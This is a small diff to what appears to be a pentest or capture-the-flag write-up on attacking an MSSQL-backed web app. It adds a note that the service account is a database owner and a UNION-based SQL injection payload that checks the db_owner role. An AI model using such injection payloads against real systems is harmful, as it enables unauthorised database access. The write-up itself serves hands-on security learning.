@@ -253,4 +253,12 @@ https://hacktricks.wiki/en/network-services-pentesting/pentesting-mssql-microsof
 
 As seen here i am running as `shop_svc`
 
+![](Pasted%20image%2020261203190004.png)
+
+Going through hacktricks and trying a few things i see i am a db owner
+
+```python
+' UNION SELECT '1',CAST(IS_ROLEMEMBER('db_owner') AS VARCHAR(10)),'3','4','5','6' -- -
+```
+
 
